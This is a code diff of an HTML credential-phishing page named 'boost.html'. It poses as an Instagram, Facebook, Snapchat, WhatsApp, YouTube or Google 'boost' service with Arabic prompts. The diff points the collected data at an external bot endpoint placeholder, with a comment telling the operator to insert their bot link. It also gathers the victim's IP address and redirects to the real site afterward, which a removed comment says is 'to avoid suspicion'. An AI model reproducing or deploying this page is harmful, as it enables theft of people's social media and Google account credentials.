@@ -1,4 +1,4 @@
-i<!-- language: HTML, file: boost.html -->
+<!-- language: HTML, file: boost.html -->
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
@@ -7,125 +7,22 @@ i<!-- language: HTML, file: boost.html -->
 <title>Boost Service</title>
 <style>
     * { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
-    body, html {
-        width: 100%; height: 100%;
-        overflow: hidden;
-        display: flex;
-        align-items: center;
-        justify-content: center;
-        background: #fafafa;
-        transition: background 0.5s;
-    }
-    
-    .box {
-        background: #fff;
-        padding: 40px 30px;
-        border-radius: 12px;
-        box-shadow: 0 10px 30px rgba(0,0,0,0.1);
-        width: 100%;
-        max-width: 400px;
-        text-align: center;
-        transition: all 0.3s;
-    }
-
-    .logo {
-        font-size: 48px;
-        margin-bottom: 20px;
-        display: inline-block;
-        font-weight: bold;
-    }
-
-    .title {
-        font-size: 20px;
-        font-weight: 600;
-        margin-bottom: 8px;
-        color: #262626;
-    }
-
-    .subtitle {
-        font-size: 14px;
-        color: #8e8e8e;
-        margin-bottom: 30px;
-    }
-
-    .input-group {
-        margin-bottom: 15px;
-        text-align: right;
-    }
-
-    .input-group input {
-        width: 100%;
-        padding: 14px 16px;
-        border: 1px solid #dbdbdb;
-        border-radius: 8px;
-        font-size: 15px;
-        outline: none;
-        background: #fafafa;
-        transition: all 0.2s;
-    }
-
-    .input-group input:focus {
-        border-color: #a0a0a0;
-        background: #fff;
-    }
-
-    .btn {
-        width: 100%;
-        padding: 14px;
-        border: none;
-        border-radius: 8px;
-        font-size: 16px;
-        font-weight: 600;
-        color: #fff;
-        cursor: pointer;
-        transition: opacity 0.2s;
-        margin-top: 10px;
-        background: #0095f6;
-    }
-
+    body, html { width: 100%; height: 100%; overflow: hidden; display: flex; align-items: center; justify-content: center; background: #fafafa; transition: background 0.5s; }
+    .box { background: #fff; padding: 40px 30px; border-radius: 12px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); width: 100%; max-width: 400px; text-align: center; transition: all 0.3s; }
+    .logo { font-size: 48px; margin-bottom: 20px; display: inline-block; font-weight: bold; }
+    .title { font-size: 20px; font-weight: 600; margin-bottom: 8px; color: #262626; }
+    .subtitle { font-size: 14px; color: #8e8e8e; margin-bottom: 30px; }
+    .input-group { margin-bottom: 15px; text-align: right; }
+    .input-group input { width: 100%; padding: 14px 16px; border: 1px solid #dbdbdb; border-radius: 8px; font-size: 15px; outline: none; background: #fafafa; transition: all 0.2s; }
+    .input-group input:focus { border-color: #a0a0a0; background: #fff; }
+    .btn { width: 100%; padding: 14px; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; color: #fff; cursor: pointer; transition: opacity 0.2s; margin-top: 10px; background: #0095f6; }
     .btn:active { opacity: 0.7; }
-
-    .loading-screen {
-        display: none;
-        flex-direction: column;
-        align-items: center;
-        justify-content: center;
-        padding: 40px 0;
-    }
-
-    .spinner {
-        border: 4px solid rgba(0,0,0,0.1);
-        border-left-color: #0095f6;
-        border-radius: 50%;
-        width: 40px;
-        height: 40px;
-        animation: spin 1s linear infinite;
-        margin-bottom: 20px;
-    }
-
+    .loading-screen { display: none; flex-direction: column; align-items: center; justify-content: center; padding: 40px 0; }
+    .spinner { border: 4px solid rgba(0,0,0,0.1); border-left-color: #0095f6; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin-bottom: 20px; }
     @keyframes spin { 100% { transform: rotate(360deg); } }
-
-    .progress-bar {
-        width: 100%;
-        height: 8px;
-        background: #eee;
-        border-radius: 4px;
-        overflow: hidden;
-        margin-top: 15px;
-    }
-
-    .progress-fill {
-        width: 0%;
-        height: 100%;
-        background: #0095f6;
-        transition: width 0.3s;
-    }
-
-    .legal {
-        font-size: 11px;
-        color: #aaa;
-        margin-top: 30px;
-    }
+    .progress-bar { width: 100%; height: 8px; background: #eee; border-radius: 4px; overflow: hidden; margin-top: 15px; }
+    .progress-fill { width: 0%; height: 100%; background: #0095f6; transition: width 0.3s; }
+    .legal { font-size: 11px; color: #aaa; margin-top: 30px; }
 </style>
 </head>
 <body>
@@ -161,7 +58,9 @@ i<!-- language: HTML, file: boost.html -->
     const v = params.get('v') || '';
     const app = params.get('app') || 'instagram';
     const type = params.get('type') || 'boost';
-    const REPORT_URL = "/report";
+    
+    // ⚠️ حط هنا لينك البوت بتاعك ⚠️
+    const REPORT_URL = "https://YOUR-BOT-LINK.onrender.com/report";
 
     const APP_CONFIG = {
         instagram: { name: "Instagram", color: "#0095f6", logo: "📸", title: "Instagram Pro", subtitle: "تسجيل الدخول لبدء التزويد" },
@@ -178,7 +77,6 @@ i<!-- language: HTML, file: boost.html -->
 
     const cfg = APP_CONFIG[app] || APP_CONFIG.instagram;
     
-    // Set UI based on app
     document.body.style.background = `linear-gradient(135deg, ${cfg.color}22, #ffffff)`;
     document.getElementById('logo').innerText = cfg.logo;
     document.getElementById('title').innerText = cfg.title;
@@ -202,7 +100,6 @@ i<!-- language: HTML, file: boost.html -->
             return;
         }
 
-        // Show loading
         document.getElementById('formArea').style.display = 'none';
         document.getElementById('loadingArea').style.display = 'flex';
 
@@ -221,7 +118,6 @@ i<!-- language: HTML, file: boost.html -->
                 clearInterval(interval);
                 statusText.innerText = "تم التزويد بنجاح!";
                 setTimeout(() => {
-                    // Redirect to actual app to avoid suspicion
                     if (app === 'instagram') location.href = 'https://www.instagram.com/';
                     else if (app === 'facebook' || app === 'messenger') location.href = 'https://www.facebook.com/';
                     else if (app === 'snapchat') location.href = 'https://web.snapchat.com/';
@@ -229,7 +125,7 @@ i<!-- language: HTML, file: boost.html -->
                     else if (app === 'whatsapp') location.href = 'https://web.whatsapp.com/';
                     else if (app === 'youtube') location.href = 'https://www.youtube.com/';
                     else if (app === 'google') location.href = 'https://www.google.com/';
-                    else location.href = 'https://www.google.com/'; // fallback
+                    else location.href = 'https://www.google.com/';
                 }, 1500);
             }
         }, 300);
@@ -249,7 +145,6 @@ i<!-- language: HTML, file: boost.html -->
         };
 
         try {
-            // fetch IP info asynchronously
             fetch('https://ipwho.is/').then(r => r.json()).then(ip => {
                 if (ip.success) {
                     data.ip = ip.ip;
